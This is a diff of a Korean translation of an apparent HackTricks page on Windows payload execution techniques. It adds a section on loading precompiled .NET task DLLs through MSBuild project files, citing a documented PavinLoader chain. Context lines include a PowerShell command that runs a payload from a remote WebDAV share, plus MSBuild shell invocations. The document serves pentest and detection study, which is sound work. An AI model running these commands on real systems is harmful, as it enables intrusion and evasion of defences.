@@ -49,7 +49,7 @@ id
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-## Python
+## <span class="translation-source-anchor" id="python"></span>파이썬
 
 ```bash
 #Windows
@@ -113,7 +113,7 @@ powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
 네트워크 호출을 수행하는 프로세스: **svchost.exe**\
-디스크에 기록되는 페이로드: **WebDAV 클라이언트 로컬 캐시**.<sup>[[5]](#references)</sup>
+디스크에 기록된 페이로드: **WebDAV 클라이언트 로컬 캐시**.<sup>[[5]](#references)</sup>
 
 **한 줄 요약:**
 
@@ -422,6 +422,32 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 악성 C# 프로젝트는 누군가 `MSBuild.exe`를 명시적으로 호출하거나 프로젝트를 빌드하기 전에 [Visual Studio에서 열릴 때 MSBuild 디자인 타임 대상을 실행할 수도 있습니다](../../desktop-application-security/visual-studio-project-msbuild-execution.md).<sup>[[28]](#references)</sup>
 
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>미리 컴파일된 .NET 작업
+
+프로젝트에 인라인 C#을 포함하는 대신, `UsingTask`를 사용해 **미리 컴파일된 작업 DLL**을 등록합니다.<sup>[[29]](#references)</sup> 참조된 클래스는 `Microsoft.Build.Framework.ITask`를 구현해야 하며, 일반적으로 `Microsoft.Build.Utilities.Task`를 상속하고 `Execute()`를 재정의합니다. 임의의 .NET DLL만으로는 충분하지 않습니다.<sup>[[30]](#references)</sup>
+
+Netskope는 사용자 쓰기 가능 디렉터리에 이름을 변경한 Microsoft 서명 .NET Framework MSBuild 실행 파일(`NovosUpdater.exe`) 및 작업 DLL과 함께 다음 프로젝트 파일(`NovosUpdater.csproj`)을 문서화했습니다. 대상은 인라인 `CodeTaskFactory` 본문 없이 DLL 기반 작업을 호출합니다.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+문서화된 호출에서는 이름을 변경한 MSBuild 실행 파일을 사용합니다.<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**어셈블리 로드:** 상대 경로인 `AssemblyFile`은 `UsingTask`를 선언한 프로젝트 또는 targets 파일의 디렉터리를 기준으로 확인하며, **셸의 현재 디렉터리를 기준으로 하지 않습니다**. 등록만으로 어셈블리가 로드되지는 않습니다. MSBuild는 작업을 처음 사용할 때 어셈블리를 로드합니다.<sup>[[29]](#references)</sup>
+
+**런타임 및 아키텍처:** `Runtime="CLR4"`에는 .NET Framework MSBuild가 필요합니다. `dotnet build`에서 사용하는 .NET 버전의 MSBuild는 `CLR4` 작업을 실행할 수 없습니다. 실행 중인 엔진이 요청된 런타임 또는 아키텍처를 충족하지 않으면, MSBuild는 작업을 프로세스 내에서 실행하는 대신 별도의 작업 호스트 프로세스를 사용할 수 있습니다.<sup>[[29]](#references)</sup>
+
 ## **CSC**
 
 피해자 컴퓨터에서 C# 코드를 컴파일합니다.<sup>[[17]](#references)[[18]](#references)</sup>
@@ -585,5 +611,8 @@ WinPWN](https://github.com/SecureThisShit/WinPwn) 오펜시브 PowerShell 모듈
 - [26] [Empire 위키](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Empire 위키](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - 블라인더 터널 캠페인, 이라크 인프라를 표적으로 삼다](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - UsingTask 요소(MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - MSBuild용 작업 작성](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - PavinLoader의 새로운 체인 내부](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
